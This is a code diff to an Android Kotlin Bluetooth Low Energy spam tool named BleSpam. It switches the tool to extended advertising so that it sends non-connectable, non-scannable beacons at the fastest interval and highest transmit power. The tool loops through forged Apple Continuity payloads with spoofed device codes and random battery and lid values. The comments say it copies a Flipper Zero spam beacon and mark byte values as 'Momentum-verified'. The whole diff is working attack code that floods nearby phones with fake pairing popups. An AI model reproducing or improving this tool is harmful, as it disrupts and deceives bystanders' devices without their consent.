@@ -4,9 +4,10 @@ import android.Manifest
 import android.annotation.SuppressLint
 import android.bluetooth.BluetoothAdapter
 import android.bluetooth.BluetoothManager
-import android.bluetooth.le.AdvertiseCallback
 import android.bluetooth.le.AdvertiseData
-import android.bluetooth.le.AdvertiseSettings
+import android.bluetooth.le.AdvertisingSet
+import android.bluetooth.le.AdvertisingSetCallback
+import android.bluetooth.le.AdvertisingSetParameters
 import android.bluetooth.le.BluetoothLeAdvertiser
 import android.content.Context
 import android.content.pm.PackageManager
@@ -42,9 +43,13 @@ object BleSpam {
     private val _lastDevice = MutableStateFlow("")
     val lastDevice: StateFlow<String> = _lastDevice
 
-    private val callback = object : AdvertiseCallback() {
-        override fun onStartSuccess(settingsInEffect: AdvertiseSettings?) {}
-        override fun onStartFailure(errorCode: Int) {}
+    private val _lastError = MutableStateFlow(0)
+    val lastError: StateFlow<Int> = _lastError
+
+    private val callback = object : AdvertisingSetCallback() {
+        override fun onAdvertisingSetStarted(set: AdvertisingSet?, txPower: Int, status: Int) {
+            if (status == AdvertisingSetCallback.ADVERTISE_SUCCESS) _sent.value++ else _lastError.value = status
+        }
     }
 
     fun needsPermission(ctx: Context): Boolean =
@@ -65,11 +70,10 @@ object BleSpam {
 
         job = scope.launch {
             while (isActive && _running.value) {
-                try { adv.stopAdvertising(callback) } catch (_: Exception) {}
+                try { adv.stopAdvertisingSet(callback) } catch (_: Exception) {}
                 val (data, name) = nextPayload(target)
                 try {
-                    adv.startAdvertising(advSettings(), data, callback)
-                    _sent.value++
+                    adv.startAdvertisingSet(advParams(), data, null, null, null, callback)
                     _lastDevice.value = name
                 } catch (_: Exception) {}
                 delay(intervalMs)
@@ -82,16 +86,22 @@ object BleSpam {
         _running.value = false
         job?.cancel()
         job = null
-        try { advertiser?.stopAdvertising(callback) } catch (_: Exception) {}
+        try { advertiser?.stopAdvertisingSet(callback) } catch (_: Exception) {}
         advertiser = null
     }
 
-    private fun advSettings(): AdvertiseSettings =
-        AdvertiseSettings.Builder()
-            .setAdvertiseMode(AdvertiseSettings.ADVERTISE_MODE_LOW_LATENCY)
-            .setTxPowerLevel(AdvertiseSettings.ADVERTISE_TX_POWER_HIGH)
+    // True ADV_NONCONN_IND: non-connectable AND non-scannable, exactly matching the Flipper's extra_beacon
+    // (aci_gap_additional_beacon_start). The simple startAdvertising API always makes a non-connectable advert
+    // scannable (ADV_SCAN_IND), which is a different PDU type from the Flipper; the extended API with
+    // setScannable(false) is the only way to emit a pure non-connectable beacon. Non-connectable means no
+    // Flags field is added, so the full 31-byte Apple payload fits. Fastest interval, highest TX power.
+    private fun advParams(): AdvertisingSetParameters =
+        AdvertisingSetParameters.Builder()
+            .setLegacyMode(true)
             .setConnectable(false)
-            .setTimeout(0)
+            .setScannable(false)
+            .setInterval(AdvertisingSetParameters.INTERVAL_MIN)
+            .setTxPowerLevel(AdvertisingSetParameters.TX_POWER_HIGH)
             .build()
 
     private fun nextPayload(target: Target): Pair<AdvertiseData, String> = when (target) {
@@ -139,10 +149,10 @@ object BleSpam {
         val payload = ByteArray(27)
         payload[0] = 0x07                                         // continuity type
         payload[1] = 0x19                                         // payload size (25)
-        payload[2] = 0x07                                         // prefix: new device
+        payload[2] = 0x01                                         // prefix (Momentum-verified)
         payload[3] = deviceCode[0]                                // device code high
         payload[4] = deviceCode[1]                                // device code low
-        payload[5] = 0x55                                         // status
+        payload[5] = 0x55                                         // status (Momentum-verified)
         payload[6] = ((Random.nextInt(10) shl 4) or Random.nextInt(10)).toByte()  // buds battery
         payload[7] = ((Random.nextInt(8) shl 4) or Random.nextInt(10)).toByte()   // case battery
         payload[8] = Random.nextInt(256).toByte()                 // lid counter
